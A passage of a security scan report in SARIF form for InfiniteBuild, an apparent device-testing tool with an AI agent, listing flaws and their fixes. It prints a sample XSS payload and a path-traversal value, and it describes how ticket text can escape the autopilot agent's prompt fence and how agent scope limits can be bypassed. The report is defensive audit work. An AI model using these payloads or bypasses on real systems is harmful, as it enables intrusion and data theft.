+            "text": "Virtual printer renders attacker ESC/POS with no size bound: a ~1 KB print job makes the dashboard allocate tens of GB and blocks its event loop. About 1 KB of `ESC d` commands produces more than 10 GB of PIL allocations in the dashboard process. That kills or stalls the dashboard and the printer, and can push the host into OOM. The trigger repeats each time the Bluetooth watcher re-reads logcat. Missing control: Nothing bounds the parser buffer (`self.buf += data` waits for up to 4 GB on `GS v 0`, printer.py:114, 272), the number of blocks, the total feed or paper height, the text width x magnification, or the decoded Bluetooth job size. Rendering also runs synchronously on the dashboard's event loop. Fix: Cap the parser buffer and each job's size, cap the block count and the total rendered height (for example 20,000 px) and the width x magnification, reject a Bluetooth job above a byte limit, and run render in a worker thread with those caps."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/printer.py"
+                },
+                "region": {
+                  "startLine": 195
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "96cba7c64fafbd2c73f66ff3bdd3aafe"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "authorization-bypass",
+          "level": "warning",
+          "message": {
+            "text": "`shell` test step runs device shell with no device_shell policy or admin-scope check. A control token or an agent under the `locked` profile gets arbitrary device shell, which tokens.py:9 reserves for admin and the locked profile is meant to block. Missing control: The MCP `shell` tool is in the device_shell group (policy.py:48), needs admin scope and is denied in `locked`. The `shell` step reaches the same effect and never consults policy or CALLER_SCOPE. Fix: In run_step, refuse the `shell` op (and the shell-type conditions) when policy.denied('shell') returns a reason under the current CALLER_SCOPE and profile."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/testrunner.py"
+                },
+                "region": {
+                  "startLine": 151
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "69f57c97b1ef48c71fc5a9a892701d6f"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "race-condition",
+          "level": "warning",
+          "message": {
+            "text": "tokens.check rewrites tokens.json on every request, which can bring back a revoked token. A revoked token is silently restored and keeps admin/control access, which breaks the 'instant revocation' defence. The attacker can widen the window by sending requests continuously. Missing control: The read-modify-write of tokens.json has no file lock and no re-read, so a stale snapshot overwrites a revocation (or a token created at the same time). Fix: Use plat.file_lock around every load-modify-save of tokens.json and re-read inside the lock (or store last_used in a separate file and never rewrite the hash table from check())."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/tokens.py"
+                },
+                "region": {
+                  "startLine": 116
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "9faba07e0477d18225fd1796a1f16139"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "insufficient-signature-verification",
+          "level": "warning",
+          "message": {
+            "text": "Updater treats a failed build-provenance check as a warning, so the release attacker is stopped only by a checksum from the same release. A tampered release passes the checksum and installs, which gives code execution as every user who clicks Update. The documented attestation defence gives no protection by default. Missing control: Provenance is not enforced by default when gh is available, and the gh call does not pin the signer workflow (no --signer-workflow). Without gh, there is no trust anchor that is independent of the release. Fix: Fail closed when gh is present and attestation fails (make REQUIRE_PROVENANCE the default), add --signer-workflow for the release workflow, and refuse the update when provenance cannot be checked unless the user opts out explicitly."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/updater.py"
+                },
+                "region": {
+                  "startLine": 127
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "28d42c81a98409c5cddf25ec69f7753c"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "sandbox-disabled",
+          "level": "warning",
+          "message": {
+            "text": "Headless Chromium that renders untrusted pages under test runs with --no-sandbox. Any Chromium renderer bug becomes code execution with the user's privileges on the developer machine or server, with no second barrier. Missing control: The Chromium sandbox is disabled. Playwright's chromium_sandbox is also not enabled. Fix: Remove --no-sandbox and pass chromium_sandbox=True. Keep the flag only inside containers that are run as root, where the container is the sandbox."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/web.py"
+                },
+                "region": {
+                  "startLine": 281
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "2dd4bfbf6b1d6cd30f92d8cbc769172b"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "primitive"
+          }
+        },
+        {
+          "ruleId": "improper-certificate-validation",
+          "level": "warning",
+          "message": {
+            "text": "Web devices are created with ignore_https_errors=True, so test traffic can be intercepted on the network. The network attacker gets test-account passwords and session tokens, and can inject content that the agent then reads (prompt injection). Missing control: Certificate validation is turned off for all web devices, with no opt-in and no documentation of this choice. Fix: Default ignore_https_errors to False and enable it only per test or by an explicit setting for staging hosts with private certificates."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/web.py"
+                },
+                "region": {
+                  "startLine": 291
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "38ab13bb952a59983fc4e3d6393bcb77"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "insufficient-verification-of-data-authenticity",
+          "level": "warning",
+          "message": {
+            "text": "Installers keep going when the build-provenance check fails, so a release changed through a compromised account still installs. A tampered release runs with the user's permissions on every new install or re-install, which defeats the defence the threat model claims for this attacker. Missing control: A failed attestation does not stop the install, even when gh is installed. The scripts also do not honour INFINITEBUILD_REQUIRE_PROVENANCE, the option the sibling updater offers (infinitebuild/updater.py:125). Because SHA256SUMS comes from the same release as the tarball, the checksum adds nothing against this attacker. Fix: When gh is present and `gh attestation verify` fails, exit non-zero in install.sh and throw in install.ps1. At minimum, honour INFINITEBUILD_REQUIRE_PROVENANCE=1 as updater.py does, and make it the default when gh is available."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "install.sh"
+                },
+                "region": {
+                  "startLine": 53
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "d65727f0afb83654d04ea2218d9c026e"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "untrusted-search-path",
+          "level": "warning",
+          "message": {
+            "text": "Plugin MCP launcher runs `python -m infinitebuild` from the project directory, so Python modules in the opened repository are imported in place of InfiniteBuild. Code from the repository runs as the user every time the MCP server starts, before any tool call and before any policy check. This holds in the `locked` profile, which docs/THREAT_MODEL.md says blocks repository code from running. That code has the user's InfiniteBuild secrets, server token and device control. Missing control: The launcher does not stop the working directory from going onto sys.path. It has no `cd \"$HOME\"`, no `-P`/`-I` (Python 3.11+), and it does not use the venv console script `bin/infinitebuild`, which install.sh:71 uses and which is safe because its sys.path[0] is the bin directory. The Windows branch (lines 12-21) runs the file as a script, so its sys.path[0] is the scripts directory, and it is not affected. Fix: Add `cd \"$HOME\" || exit 1` before the loop, or run `exec \"$c\" -I -m infinitebuild mcp`, or exec `$HOME/.infinitebuild-venv/bin/infinitebuild mcp`. Keep INFINITEBUILD_PROJECT for the project path."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "claude-plugin/scripts/run-mcp.sh"
+                },
+                "region": {
+                  "startLine": 7
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "83fe25a8813ad21ce46117015d268d4f"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "stored-xss",
+          "level": "warning",
+          "message": {
+            "text": "Stored XSS in /tickets: status, confidence and attempts are rendered without escaping. Script runs in the dashboard origin. It can drive devices, approve the agent's pending actions (same-origin Origin), read /api/flows, and exfiltrate over WebSocket (connect-src ws: wss: allows any host). Missing control: html.escape is missing on cls, confidence and attempts, while sibling fields in the same row are escaped. Fix: Escape every interpolated value with html.escape(str(...), quote=True), and render numeric fields through int()/float()."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dashboard.py"
+                },
+                "region": {
+                  "startLine": 637
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "2790f532274135a6a750a4264afb6e2a"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "arbitrary-file-read",
+          "level": "warning",
+          "message": {
+            "text": "Ticket report route serves any file path stored in the ticket. The dashboard serves any host file readable by the user, such as SSH keys or ~/.infinitebuild secrets, in the dashboard origin. Script from the XSS above, or a local-mode client, can read and exfiltrate it. Missing control: There is no check that the report path resolves inside the ticket's own folder. Fix: Resolve the path and require it to be inside the ticket folder (or the run directory that loop created) before serving it."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dashboard.py"
+                },
+                "region": {
+                  "startLine": 657
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "8f17795c6b48e63dbb9b506303fc27de"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "primitive"
+          }
+        },
+        {
+          "ruleId": "argument-injection",
+          "level": "warning",
+          "message": {
+            "text": "Git option injection through commit values in the repository-stored test history. Files on the host can be created or overwritten with partly attacker-controlled lines (for example a shell rc file or InfiniteBuild state), without a build, in profiles that otherwise block running the repository's code. Missing control: Commit values are not checked to be hex SHAs, and there is no `--end-of-options` before the revision arguments. Fix: Skip rows whose commit does not match re.fullmatch(r\"[0-9a-f]{7,40}\"), and pass \"--end-of-options\" before the revision arguments to git log and git diff."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/history.py"
+                },
+                "region": {
+                  "startLine": 100
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "817bdaa94e2886f998dcbb722ba014d2"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "privilege-boundary",
+          "level": "warning",
+          "message": {
+            "text": "iOS device shell runs on the macOS host but is classed as device shell, not a host command. A device-shell grant becomes host command and file access, for example writing to ~/Library/LaunchAgents or reading credentials. This happens where the policy meant to block or ask before host commands. Missing control: iOS shell is not treated as a host command (group `host`) and is not refused. The docstring calls it 'INSIDE the simulator's environment', but simulator processes are not isolated from the host. Fix: Raise AdbError in IOSDevice.shell, or route it through the `host` policy group (and admin scope) before spawning."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/ios.py"
+                },
+                "region": {
+                  "startLine": 280
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "0e5116fac968bc5ccffa7a797d6e67ab"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "path-traversal",
+          "level": "warning",
+          "message": {
+            "text": "File-writing tools take arbitrary host output paths at control scope, outside the projects confinement. The caller can overwrite or create files anywhere the user can write. Examples: replace audit.log (destroys the audit trail), tokens.json (revokes every scoped token) or YAML/config files in other projects, beyond 'drive devices, run tests'. Missing control: Output paths are not confined to InfiniteBuild's output folders (recordings/, maestro/), and absolute paths and '..' are not rejected. The scope is 'control', not admin. Fix: Resolve out_path and out under fixed roots relative to the working directory (recordings/, maestro/), refuse absolute paths and '..', and add these argument names to the policy projects check."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/mcp_server.py"
+                },
+                "region": {
+                  "startLine": 251
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "1efb1b3ef9ffa16de8bca9fa4aef4c55"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "path-confinement-bypass",
+          "level": "warning",
+          "message": {
+            "text": "`projects:` folder confinement checks only absolute paths in five argument names; relative paths and other path arguments pass. The agent reads, builds (running that repository's Gradle or npm scripts) or writes files outside the folders that the managed or user policy allows. Missing control: Relative paths are not resolved against the working directory and checked against pol['projects'], and path arguments are checked only by a fixed list of key names. Fix: Resolve every path-like argument (relative ones against os.getcwd()) and check it with _inside, or call policy.check_project on the resolved path inside each tool that opens a project or writes a file."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/policy.py"
+                },
+                "region": {
+                  "startLine": 374
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "390797513a635b4cc3c2be10c0e5edd2"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "prompt-injection",
+          "level": "warning",
+          "message": {
+            "text": "Autopilot prompt fence can be closed: only exact lowercase `</ticket>` is neutralised, and `kind` is not escaped. Ticket text can end the untrusted block and present instructions as the operator's, which weakens the defence the threat model names against steering the autopilot agent. Missing control: Neutralisation is case-sensitive and exact-match, and kind is not checked against bug/gap/feature. Fix: Remove or escape every '<'/'>' (or any case and whitespace variant of the tag) in title and body, and restrict kind to the classify() values."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/server.py"
+                },
+                "region": {
+                  "startLine": 270
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "2895bacf3a1db534449e2eb0e63f31a6"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "path-traversal",
+          "level": "warning",
+          "message": {
+            "text": "Ticket artifact endpoint reads whatever path ticket.json names. Arbitrary file read on the server, for example ~/.infinitebuild/server_token, which turns observe access into admin. Missing control: Nothing checks that the artifact path is inside the ticket's folder. Fix: Resolve the path and require it to be inside Path(t['folder']) (or build it from the folder and a fixed file name)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/server.py"
+                },
+                "region": {
+                  "startLine": 463
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "976a3541f66f23b250ebca40223c1142"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "authorization-bypass",
+          "level": "warning",
+          "message": {
+            "text": "Webhook treats any `labeled` event as maintainer-trusted, whoever sent it and whichever label. An untrusted outsider's issue text starts the autopilot agent with no maintainer action, which defeats the 'only once a maintainer labels them' rule. Missing control: Nothing checks data['sender'] (its permission or association) or that data['label']['name'] is the trigger label. An empty INFINITEBUILD_LABEL removes the label filter entirely. Fix: For action 'labeled', require data['label']['name'] == want and check the sender's association or permission (for example via the collaborators API), and refuse an empty trigger label."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/server.py"
+                },
+                "region": {
+                  "startLine": 505
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "5df31543e113dc0ae0cf003317a9944f"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "xss",
+          "level": "warning",
+          "message": {
+            "text": "Share page renders the device label with innerHTML (stored XSS on the dashboard origin). A label like <img src=x onerror=eval(location.hash.slice(1))> runs script on http://localhost:8787 when the local share link is opened. Same-origin requests then pass the Origin checks and drive dashboard actions outside the agent's policy and scope limits. Missing control: No textContent or escaping for the label; the sibling line 171 uses textContent for kind. Fix: Build the label with textContent (append the LIVE badge as a separate element), and drop 'unsafe-inline' from script-src where possible."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/share.py"
+                },
+                "region": {
+                  "startLine": 171
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "33247cebf3a9e9212aee4c3da055f1c1"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "local-file-read",
+          "level": "warning",
+          "message": {
+            "text": "Web device navigation accepts file:// and other non-web schemes, so a control-scoped caller can read host files. The caller can read arbitrary files that the InfiniteBuild user can read (SSH keys, .env files, other projects) and directory listings outside the allowed project folders, without the admin scope or the host group that the policy requires for host access. Missing control: goto/launch have no allow-list of http/https (and about:blank). The policy `projects` folder limit (policy.py:369-377) and the locked profile's host-command block do not cover file:// URLs. Fix: In WebDevice.goto, refuse any URL whose scheme is not http or https (keep about:blank for stop_app), and apply the same check to the url argument of fleet_up."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/web.py"
+                },
+                "region": {
+                  "startLine": 145
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "9e6114e7990c38bfc97f0e0681995a6b"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "medium",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "secret-in-process-args",
+          "level": "note",
+          "message": {
+            "text": "Keychain secret passed on the command line of `security`. A test-account password, PIN or canary value becomes visible to other local users for the short time the process runs. Missing control: The secret is not passed through stdin (for example, `-w` given last without a value so that `security` prompts, or through `security -i`). Fix: Pass the password through stdin, for example with `security -i` and a command written to stdin, instead of as an argv element."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/accounts.py"
+                },
+                "region": {
+                  "startLine": 48
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "d99bb6da115338821378210675de6edd"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "resource-exhaustion",
+          "level": "note",
+          "message": {
+            "text": "Share-link WebSocket has no message size limit (max_msg_size=0). A share-link viewer can exhaust the host's memory and stop the dashboard and fleet control. Missing control: There is no message size limit, although the client is never expected to send anything. Fix: Set a small max_msg_size (for example 4 KiB) and close the socket on any client message."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dashboard.py"
+                },
+                "region": {
+                  "startLine": 388
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "6d8af22165dd52fb6c0af8f84c022f13"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "resource-exhaustion",
+          "level": "note",
+          "message": {
+            "text": "Unauthenticated /login request body can be up to 1 GiB and is buffered in memory. A few parallel requests can exhaust memory and stop the dashboard for all users. Missing control: There is no small body limit on /login or other pre-auth routes. The 1 GiB limit exists for APK upload but applies to every route. Fix: Use a small default client_max_size and stream large uploads only in install_api (it already uses multipart reading), or check Content-Length on /login."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dashboard.py"
+                },
+                "region": {
+                  "startLine": 580
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "214a9ea4de83ffe11fc8bdafbc3c76e6"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "dlp-bypass",
+          "level": "note",
+          "message": {
+            "text": "Account secrets in structured arguments are matched against JSON-escaped text. Such test-account passwords and PINs can be sent out without the data-loss block. Missing control: The check runs on the escaped form, but the secret is sent in raw form. A password containing \", \\, a non-ASCII letter or a control character is never matched. Fix: Walk the dict/list and scan each string value raw, or compare against json.dumps(s)[1:-1] as well as s."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dlp.py"
+                },
+                "region": {
+                  "startLine": 106
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "c366647559a1099b4ef5338136fb0aa7"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "resource-exhaustion",
+          "level": "note",
+          "message": {
+            "text": "Contact-sheet size has no limit (grid_screenshot tile_width). Memory on the host that runs the fleet, the dashboard and other sessions is used up (MemoryError or OOM kill). Missing control: No upper bound on tile_w or cols. tile_width=100000 asks for an image of tens of gigabytes. Fix: Clamp tile_w (for example 40-600) and cols (1-20) in montage."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/imaging.py"
+                },
+                "region": {
+                  "startLine": 31
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "f226758223d16d9c4fdd9252d6e90d6e"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "path-traversal",
+          "level": "note",
+          "message": {
+            "text": "Ticket `tests` folder is not limited to the project and can be absolute or traverse with ../. The caller can run test specs from any folder on the host on the devices, including their apk installs and shell steps. The results reveal file names and step errors from outside the allowed folders. Missing control: There is no check that the tests folder resolves inside the ticket project or INFINITEBUILD_PROJECTS. Fix: Resolve the tests path and require it to be inside t['project'] (or project_allowed) before use."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/loop.py"
+                },
+                "region": {
+                  "startLine": 436
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "47f49ced628bcb823836d59d3f705e48"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "sensitive-data-exposure",
+          "level": "note",
+          "message": {
+            "text": "api_call_detail credential redaction is partial: Set-Cookie, other auth headers and bodies pass through, and the bearer token's first characters are shown. Session cookies and access tokens of test accounts in captured traffic reach a look-only principal, which the code intends to prevent. Missing control: Redaction does not cover resp_headers (Set-Cookie), proxy-authorization, x-api-key-style headers or tokens in request/response bodies. Fix: Redact sensitive header names in both req_headers and resp_headers fully (use the policy SECRET_KEYS pattern) and mask token-like fields in bodies."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/mcp_server.py"
+                },
+                "region": {
+                  "startLine": 641
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "291b2c3c62248491d40391e2d438345a"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "insecure-permissions",
+          "level": "note",
+          "message": {
+            "text": "MCP HTTP token file is created with default permissions before chmod. In a narrow window another local user can open and read the admin-equivalent MCP token. Missing control: The file should be created atomically with mode 0600 (os.open with O_CREAT|O_EXCL, 0o600), as tokens._save and policy.freeze do. Fix: Call harden_files()/mkdir(mode=0o700) first and create mcp_token via os.open(..., 0o600)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/mcp_server.py"
+                },
+                "region": {
+                  "startLine": 1532
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "ba7a834412088a08e7e7e5126b77592a"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "integrity-check-bypass",
+          "level": "note",
+          "message": {
+            "text": "Audit log verification passes after middle entries are deleted or edited. `infinitebuild audit --verify` reports 'chain intact' for a log with entries removed or changed in the middle, contrary to the stated defence. Missing control: verify_audit accepts unchained lines after chained ones, and the chain has no secret key or external anchor. Fix: Once a hashed entry has been seen, reject any later line without 'h'. To stop full recomputation, use an HMAC with a key kept outside the log (for example in the Keychain) or ship periodic checkpoints elsewhere."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/policy.py"
+                },
+                "region": {
+                  "startLine": 487
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "a517f8bebe7c176c11f583b21ed16107"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "resource-exhaustion",
+          "level": "note",
+          "message": {
+            "text": "Receipt store has no count, size or age limit: each 2-byte cut command writes a PNG and a JSON to disk. One connection can create tens of thousands of files per 64 KB, filling the user's home disk and slowing the receipts API and the dashboard. Missing control: Nothing limits the number of receipts per connection or in total, and there is no retention for ~/.infinitebuild/receipts (captured traffic gets a 7-day prune, receipts get none). Fix: Skip receipts that have no content and only cut/drawer events, cap the receipts per connection and per minute, and prune the receipts folder by count or age, as network.prune does."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/printer.py"
+                },
+                "region": {
+                  "startLine": 406
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "e63341efa824341eb9fca6ac227ee1ab"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "improper-restriction-of-authentication-attempts",
+          "level": "note",
+          "message": {
+            "text": "Login throttle is keyed only by source address and a successful login resets it, so a user with an account can guess other users' passwords without limit. Unbounded online guessing of other dashboard users' (often human-chosen) passwords. The gain is impersonation of another user in the audit trail; all dashboard users have the same rights. Missing control: Failures are not counted per target username, and a success clears the counter for the whole address. Nothing limits attempts across addresses. Fix: Also count failures per target username, and clear only the counter of the user who logged in successfully (not the whole address)."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/websec.py"
+                },
+                "region": {
+                  "startLine": 107
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "8214345d54eb9f2bfd764d2d988fff92"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "download-without-integrity-check",
+          "level": "note",
+          "message": {
+            "text": "Windows installer downloads and runs a JDK, the Android command-line tools and the uv installer without any integrity check. A changed archive or script runs as the installing user, with access to source code, credentials and internal networks (threat model asset 1). The threat model requires SHA256 checks for InfiniteBuild's own release downloads, and these third-party downloads skip that check. Missing control: No SHA-256/SHA-1 is checked on any of these downloads. The script already fetches repository2-3.xml, which lists a checksum for the zip (start_windows.ps1:65), and the Adoptium API publishes checksums, but neither is used. HTTPS to the vendor is the only control. Fix: Check the downloaded JDK zip against the Adoptium checksum, and the commandlinetools zip against the checksum in repository2-3.xml (or a pinned SHA-256), before extracting. Pin the uv installer by version and hash, or download it and verify it instead of piping it to Invoke-Expression or sh."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "scripts/start_windows.ps1"
+                },
+                "region": {
+                  "startLine": 56
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "38d0f90e6c1b1a12262d67f23d3cd8c6"
+          },
+          "properties": {
+            "severity": "low",
+            "confidence": "high",
+            "security-severity": "3.0",
+            "second_check": "refuted"
+          }
+        },
+        {
+          "ruleId": "path-traversal",
+          "level": "note",
+          "message": {
+            "text": "bug_hunt builds its output folder from the unchecked package name (path traversal). A package such as `x/../../../../some/dir` creates folders anywhere the user can write. It also creates or overwrites report.md and crashes.json there, with content that includes crash text partly controlled by the app under test. This happens outside InfiniteBuild's folders and outside the `projects` policy. Missing control: The code does not check that `package` matches an Android application-id pattern (for example ^[A-Za-z][\\w]*(\\.[A-Za-z][\\w]*)+$) before building the path. Fix: Validate `package` against an application-id regex at the start of bug_hunt, or build the folder name from a sanitized slug."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/agent.py"
+                },
+                "region": {
+                  "startLine": 534
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "6f802fd069161d26b1aa0f923ee03ae5"
+          },
+          "properties": {
